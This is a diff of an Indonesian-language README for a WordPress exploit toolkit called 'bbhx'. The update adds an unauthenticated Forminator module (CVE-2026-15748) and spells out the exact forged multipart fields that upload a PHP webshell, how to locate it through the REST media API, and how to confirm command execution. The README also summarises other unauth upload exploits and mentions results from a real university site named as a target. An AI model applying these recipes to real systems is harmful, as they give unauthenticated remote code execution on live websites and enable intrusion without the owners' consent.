@@ -1,6 +1,6 @@
 # bbhx — WordPress Exploit Toolkit
 
-**Versi:** `2.1.0`
+**Versi:** `2.2.0`
 **Bahasa:** PHP 8.1+ (single file, CLI)
 **Dites di:** Windows + PHP 8.2.12, WordPress 7.2 (lab lokal)
 **Metode:** recon → cari vuln → unauth / brute / login → **dapetin webshell PHP** → eksekusi command
@@ -23,7 +23,18 @@ Yang diambil dari pendekatan `php2shell` cuma **metodenya** — pola umum recon 
 
 ## Versi
 
-### v2.1.0 (rilis terakhir) — modul PRO Elements / Elementor Pro (CVE-2026-32475)
+### v2.2.0 (rilis terakhir) — modul Forminator (CVE-2026-15748)
+
+- **Modul unauth baru** buat `forminator` ≤ 1.56.1:
+  - Discovery: daftar halaman kandidat (REST `pages`/`posts`, fallback link homepage + sitemap) → parse form custom Forminator (`<form class="...forminator-custom-form..." data-form-id="...">`) → ambil `form_id`, `action`, `form_type`, `render_id`, `page_id`, `current_url`, `forminator_nonce`, field **Upload**, dan kandidat **carrier Select** (`select-N`).
+  - Isian required lain (text/email/url/number/tanggal/dll) diisi dummy heuristic; **honeypot `input_N` sengaja di-skip** (gak dikirim). Nonce kalau gak ada di HTML diambil via `POST wp-admin/admin-ajax.php` `action=forminator_get_nonce&form_id=<id>`.
+  - Eksploit: kirim multipart ke `wp-admin/admin-ajax.php` (`action=forminator_submit_form_custom-forms`) berisi **forged record di field Select**: `select-1[return]=1`, `select-1[name]=bbhxpwn`, `select-1[field_type]=upload`, `select-1[field_array][element_id]=bbhxpwn`, `file-type=single`, `upload-method=single`, `custom-files=1`, `filetypes[]=jpg`, `additional-type=ph(p)|text/x-php`, `use_library=1`. plus file dummy PNG di field Upload asli (biar `has_upload=true` dan field required lolos) + payload `.php` di field `bbhxpwn`.
+  - Kenapa lolos: validasi ekstensi Forminator 1.56.1 pakai `wp_check_filetype()` dgn key regex `ph(p)` (dari `additional-type`) → `.php` cocok; blokir ekstensi asli (`explode('|')` vs `,`) belum ada di versi ini. `use_library=1` bikin file didaftarkan sebagai **attachment** (`wp_insert_attachment`) → URL dicari lewat REST media (`/?rest_route=/wp/v2/media&search=<basename>` atau `/wp-json/wp/v2/media`), filter nama `-<shell>.php`, lalu diverifikasi `?bbhx=echo BBHX_OK`.
+  - Versi **1.56.2** (patched) → modul langsung warning "sudah ditambal" dan skip (gak buang request).
+- **Deteksi versi Forminator** ambil dari heading changelog pertama di `readme.txt` (`= 1.56.1 (...)`), karena `Stable tag` di readme bisa basi (`1.56.0` padahal isi plugin 1.56.1).
+- `selftest` nambah 2 cek: matching versi `forminator` (1.56.1 kena, 1.56.2 aman) + parser `forminator_parse_forms()` (form_id, carrier `select-1`, upload, dummy required, honeypot skip).
+
+### v2.1.0 — modul PRO Elements / Elementor Pro (CVE-2026-32475)
 
 - **Modul unauth baru** buat `pro-elements` & `elementor-pro` ≤ 4.2.1:
   - Cari halaman published (REST `pages` + `posts`, fallback link homepage + sitemap) → parse `<form class="elementor-form">` → ambil `post_id`, `form_id`, dan field `<input type="file" name="form_fields[...]">` yang **non-required**.
@@ -234,7 +245,7 @@ php bbhx.php selftest
 4. **Acquire shell** (`acquire_shell()`), urutan strateginya:
    1. **Cache** — shell lama di state file masih hidup? pakai itu.
    2. **elFinder unauth (wp-file-manager ≤ 6.8, CVE-2020-25213)** — `cmd=open` ke `wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php` buat dapet `cwd.hash` + `cwd.url`, lalu `cmd=upload` ke root volume (`lib/files/`). Fallback bikin subfolder `bbhx` via `cmd=mkdir`.
-   3. **Plugin unauth lain** (semua tanpa kredensial, dicoba kalau plugin terdeteksi): `simple-file-list` ≤ 4.2.2, `revslider` ≤ 3.0.95, `wp-symposium` ≤ 14.11, `pro-elements` / `elementor-pro` ≤ 4.2.1. Detail di [Modul unauth](#modul-unauth-tanpa-kredensial).
+   3. **Plugin unauth lain** (semua tanpa kredensial, dicoba kalau plugin terdeteksi): `simple-file-list` ≤ 4.2.2, `revslider` ≤ 3.0.95, `wp-symposium` ≤ 14.11, `pro-elements` / `elementor-pro` ≤ 4.2.1, `forminator` ≤ 1.56.1. Detail di [Modul unauth](#modul-unauth-tanpa-kredensial).
    4. **Login**, lalu coba berurutan:
       - **REST media upload** — `POST /?rest_route=/wp/v2/media` + `X-WP-Nonce` (normalnya ditolak WP karena mime `.php` gak diizinkan; tetap dicoba kalau-kalau ada filter mime).
       - **Plugin zip upload** — zip plugin `bbhxshell` lewat `plugin-install.php?tab=upload` → `update.php?action=upload-plugin` → shell di `wp-content/plugins/bbhxshell/bbhxshell.php`.
@@ -257,6 +268,7 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
 | `wp-symposium` | ≤ 14.11 | CVE-2014-10021 | `wp-content/plugins/wp-symposium/server/php/index.php` (atau `mobile-files/server/php/index.php`) multipart `uploader_uid`, `uploader_dir`, `uploader_url`, `files[]` | `wp-content/plugins/wp-symposium/server/php/<rand>/<shell>` atau `/<rand>/<shell>` |
 | `pro-elements` | ≤ 4.2.1 | CVE-2026-32475 | `wp-admin/admin-ajax.php` → `action=elementor_pro_forms_send_form` + multipart `form_fields[<field>][0]` (file kosong) & `[1]` (payload) | `wp-content/uploads/elementor/forms/<uniqid>.php` |
 | `elementor-pro` | ≤ 4.2.1 | CVE-2026-32475 | sama kayak `pro-elements` (plugin Elementor Pro asli) | `wp-content/uploads/elementor/forms/<uniqid>.php` |
+| `forminator` | ≤ 1.56.1 | CVE-2026-15748 | `wp-admin/admin-ajax.php` → `action=forminator_submit_form_custom-forms`, forged record di field Select (`return=1`, `field_type=upload`, `field_array[additional-type]=ph(p)|text/x-php`) + upload payload | `wp-content/uploads/forminator/<form_id>_<wp_hash>/uploads/<random12>-<shell>.php` (URL dicari via REST media) |
 
 ### Catatan per modul
 
@@ -276,7 +288,14 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
   - **Versi > 4.2.1 (patched)**: modul langsung bilang "sudah ditambal" dan nyaranin kredensial. Kalau dipaksa (`--pe-alt`), tool coba upload biasa pakai ekstensi PHP alternatif `php8`/`php9`/`php10` — cuma lolos kalau admin nyantumin ekstensi itu di `file_types` field; seringnya **ke-upload tapi gak dieksekusi** server sebagai PHP (di `php -S` cuma `.php` yg dieksekusi). Jujur di output, gak dibesarin.
   - **Hasil probe / upload path**: shell selalu mendarat di `wp-content/uploads/elementor/forms/` (dibuat plugin saat upload pertama). Kalau `wp_upload_dir()` site-nya di-alias (mis. `/storage/`), file tetap di path itu; tool pakai URL default `/wp-content/uploads/elementor/forms/`.
   - **Server yang nge-blok `.php` di `wp-content`** (mis. nginx + WordOps deny rule): file shell upload bakal dibalas `403` (bukan dieksekusi) → modul lapor "file ketemu TAPI tidak dieksekusi" atau "nama file tidak ketemu". Itu perilaku server, bukan bug tool.
-- **Deteksi versi** — `simple-file-list`, `wp-symposium`, `wp-file-manager`, `elementor-pro` dari `readme.txt` (`Stable tag`); `pro-elements` `readme.txt`-nya 0 byte → versi diambil dari `changelog.txt` (heading pertama: `#### 4.1.0 - 2026-05-26`); `revslider` premium gak punya `readme.txt` → `release_log.txt` atau header `revslider.php`. File penanda non-`readme.txt`: `probe_plugin_statics()` (statis) & `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200 — di server nginx yg deny `.php` di `wp-content`, file penanda `.php` balas 403 dan **tidak** dihitung biar gak false positive).
+- **forminator (CVE-2026-15748)** — modul unauth untuk Forminator custom form ≤ 1.56.1:
+  - **Syarat target**: plugin Forminator **≤ 1.56.1** (patched 1.56.2: blocklist ekstensi + validasi record diperketat), ada halaman published berisi form custom Forminator dengan field **Upload** (single/non-AJAX lebih aman; multiple+AJAX di-skip sistem) dan field **Select** (`select-N`, non-multiple) buat carrier forged record. Field required lain otomatis diisi dummy; kalau ada captcha, submit ditolak dan modul lapor alasan dari respons.
+  - **Yang dikirim**: `POST /wp-admin/admin-ajax.php` multipart. Field Select carrier diganti array forged: `return=1`, `name=bbhxpwn`, `field_type=upload`, `field_array[element_id]=bbhxpwn`, `field_array[file-type]=single`, `field_array[upload-method]=single`, `field_array[custom-files]=1`, `field_array[filetypes][0]=jpg`, `field_array[additional-type]=ph(p)|text/x-php`, `field_array[use_library]=1`. Field Upload asli diisi PNG 1×1 valid (`upload-1=placeholder.png`) supaya `has_upload=true`; payload shell dikirim di field `bbhxpwn` (`filename=<shell>.php`).
+  - **Kenapa lolos**: di 1.56.1, `set_field_data()` menerima array `return` dari Select tanpa sanitasi/validasi biasa, lalu `process_uploads()` memprosesnya sebagai field upload dgn `field_array` dari kita. Key `ph(p)` di `additional-type` dibaca `wp_check_filetype()` sebagai regex → `.php` dianggap cocok, sementara daftar blokir ekstensi belum memecah `|` dgn benar.
+  - **Nama file & URL**: nama file = `<12 karakter random>-<shell>.php` di `wp-content/uploads/forminator/<form_id>_<wp_hash(form_id)>/uploads/` — gak bisa ditebak. Karena `use_library=1`, Forminator bikin attachment (`wp_insert_attachment`), jadi URL dicari lewat REST media (`/wp-json/wp/v2/media?search=<basename>` atau `/?rest_route=/wp/v2/media&search=<basename>`), lalu diverifikasi `?bbhx=echo BBHX_OK`. Kalau REST media diblok atau form pakai field payment (upload masuk folder tmp, bukan attachment), modul jujur bilang file gak ketemu.
+  - **Catatan eksekusi**: Forminator nulis `.htaccess` di `wp-content/uploads/forminator/` yang mematikan eksekusi PHP di **Apache** (`SetHandler none`, `php_flag engine off`). Di lab `php -S` `.htaccess` diabaikan jadi shell jalan; di Apache/nginx yang deny PHP di uploads modul bakal lapor "file ketemu di media tapi tidak dieksekusi sbg PHP" — itu perilaku server, bukan bug tool.
+  - **Versi**: `readme.txt` Forminator punya `Stable tag` basi (1.56.1 zip nulis `1.56.0`), jadi enum pakai heading changelog pertama (`= 1.56.1 (...)`) buat slug ini.
+- **Deteksi versi** — `simple-file-list`, `wp-symposium`, `wp-file-manager`, `elementor-pro`, `forminator` (khusus Forminator: changelog pertama di `readme.txt`) dari `readme.txt`; `pro-elements` `readme.txt`-nya 0 byte → versi diambil dari `changelog.txt` (heading pertama: `#### 4.1.0 - 2026-05-26`); `revslider` premium gak punya `readme.txt` → `release_log.txt` atau header `revslider.php`. File penanda non-`readme.txt`: `probe_plugin_statics()` (statis) & `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200 — di server nginx yg deny `.php` di `wp-content`, file penanda `.php` balas 403 dan **tidak** dihitung biar gak false positive).
 
 ### Hasil tes lab lokal
 
@@ -290,12 +309,15 @@ Lab: WordPress 7.2 + SQLite, PHP 8.2.12, `php -S 127.0.0.1:8080`. Semua tes **ta
 | `wp-symposium` | 14.11 (non-aktif) | downloads.wordpress.org | `vuln` hit CVE-2014-10021; `shell` → `[wp-symposium (UploadHandler)]`; `cmd`, `exploit`, `--json` jalan |
 | `pro-elements` | 4.1.0 (aktif) | zip proelements.org | `vuln` hit CVE-2026-32475; `shell` **tanpa `-U/-P`** → `[pro-elements (CVE-2026-32475 form upload)]`, ketemu via 8.790 probe (~8 dtk di lab); `cmd` jalan; `--json` jalan |
 | `pro-elements` | 4.4.2 (aktif, patched) | zip proelements.org | `vuln` gak hit; `shell` → peringatan "sudah ditambal" + saran kredensial (gak crash); `shell --pe-alt` → `.php8` ke-upload tapi **gak dieksekusi** `php -S` → output jujur "file ketemu TAPI tidak dieksekusi sebagai PHP" |
+| `forminator` | 1.56.1 (aktif) | zip Forminator (wp.org) | `vuln` hit CVE-2026-15748; `shell` **tanpa `-U/-P`** → `[forminator (CVE-2026-15748 forged upload)]`, URL ketemu via REST media, `cmd` jalan; dites di 2 form lab: form biasa (Upload + Select) & form dgn **text/email/upload/select required** (dummy + PNG valid lolos) |
+| `forminator` | 1.56.2 (aktif, patched) | zip Forminator (wp.org) | enum baca versi 1.56.2 dari changelog; `shell` → warning "sudah ditambal" + skip, gak ada file ke-upload |
 
 Catatan jujur soal tes:
 
 - Binary `revslider` **3.0.95 persisnya** gak ketemu sumber publiknya; yang dites adalah **2.3.91 asli** (masih dalam rentang rentan `< 3.0.96`) yang jalur `update_plugin`-nya sama dengan exploit CVE-2014-9735. Di PHP 8.2 plugin ini perlu 1 baris shim kompatibilitas di lab (`create_function()` di `inc_php/functions_wordpress.class.php` diganti closure); gak ada patch keamanan yang diubah.
 - `simple-file-manager ≤ 2.4.1` **tidak dipakai** karena gak ada bukti vuln-nya (plugin aslinya cuma viewer/editor sampai 1.3.1 dan udah ditutup 2022).
 - `pro-elements` di lab = plugin asli dari zip `proelements.org` (4.1.0 & 4.4.2), gak disuntik patch.
+- `forminator` di lab = plugin asli dari zip (1.56.1 & 1.56.2), gak disuntik patch. Form lab dibikin lewat `wp-cli eval-file` (form custom + halaman shortcode `[forminator_form id="..."]`); versi 1.56.1 zip nulis `Stable tag: 1.56.0` di readme tapi changelog teratas `= 1.56.1`, jadi enum ambil changelog. Eksekusi shell di lab jalan karena `php -S` abaikan `.htaccess` Forminator; di Apache `.htaccess` itu bakal matiin PHP di folder uploads (lihat catatan modul).
 
 ### Hasil tes target asli (usbypkp.ac.id)
 
@@ -328,7 +350,7 @@ Bukan lab — target beneran yang lo punya (nggak diubah apa-apa, cuma baca + su
 
 ```json
 {
-  "tool": { "name": "bbhx", "version": "2.1.0" },
+  "tool": { "name": "bbhx", "version": "2.2.0" },
   "target": "http://127.0.0.1:8080",
   "shell": {
     "url": "http://127.0.0.1:8080/wp-content/uploads/elementor/forms/6b35102e27264.php",
@@ -407,6 +429,7 @@ rm -f /tmp/bbhx_*
   - `wp-content/plugins/revslider/temp/update_extract/` (isinya `<shell>.php` + `revslider.zip`)
   - `wp-content/plugins/wp-symposium/server/php/bbhx*/` (atau `<docroot>/bbhx*/` kalau shell mendarat di root web)
   - `wp-content/uploads/elementor/forms/*.php` (hasil exploit PRO Elements / Elementor Pro; folder + `index.php`/`.htaccess`-nya biarin aja kalau formnya masih dipakai)
+  - `wp-content/uploads/forminator/<form_id>_<hash>/uploads/*.php` + file dummy `*.png` (hasil exploit Forminator; di WordPress asli file ini juga muncul sebagai attachment Media, hapus lewat Media Library / `wp post delete <id> --force` biar bersih)
 - Hapus state/cookie lokal: `Remove-Item "$env:TEMP\bbhx_*" -Force`.
 
 ---
@@ -426,7 +449,7 @@ DB bawaan ada di fungsi `vuln_db()` dalam `bbhx.php` — formatnya array:
 
 Entri cocok kalau versi terdeteksi `<= max` (`version_compare`). Daftar plugin yang di-probe (selain yang kelihatan di HTML) ada di `probe_plugin_slugs()`; file penanda plugin ada di `probe_plugin_statics()` (statis: readme / changelog / license / release_log) dan `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200).
 
-Isi bawaan **v2.1.0**:
+Isi bawaan **v2.2.0**:
 
 | Target | Versi rentan | CVE | Keterangan |
 |---|---|---|---|
@@ -437,6 +460,7 @@ Isi bawaan **v2.1.0**:
 | `wp-symposium` | ≤ 14.11 | CVE-2014-10021 | `UploadHandler` unauth upload |
 | `pro-elements` | ≤ 4.2.1 | CVE-2026-32475 | Elementor Form File Upload: file kosong di index 0 bikin validasi `return` → upload `.php` unauth |
 | `elementor-pro` | ≤ 4.2.1 | CVE-2026-32475 | sama (plugin Elementor Pro asli) |
+| `forminator` | ≤ 1.56.1 | CVE-2026-15748 | Forminator custom form: forged Select record → upload `.php` unauth |
 
 ---
 
@@ -458,3 +482,4 @@ bbhx/
 - CVE-2014-10021 — WP Symposium ≤ 14.11 `UploadHandler.php` unrestricted file upload; EDB-35543
 - CVE-2017-5487 — WordPress ≤ 4.7.1 REST API content injection
 - CVE-2026-32475 — Elementor Pro / PRO Elements ≤ 4.2.1 `modules/forms/fields/upload.php` `validation()` pakai `return` (bukan `continue`) saat field upload non-required ketemu file kosong (`UPLOAD_ERR_NO_FILE`) → file payload berikutnya lolos validasi; PoC/Nuclei: `CVE-2026-32475.yaml`, Patchstack (timing brute-force nama file), Wordfence
+- CVE-2026-15748 — Forminator ≤ 1.56.1 custom form: forged Select record (`return=1`, `field_type=upload`, `field_array[additional-type]=ph(p)|text/x-php`) → unauth upload `.php` (fixed 1.56.2)
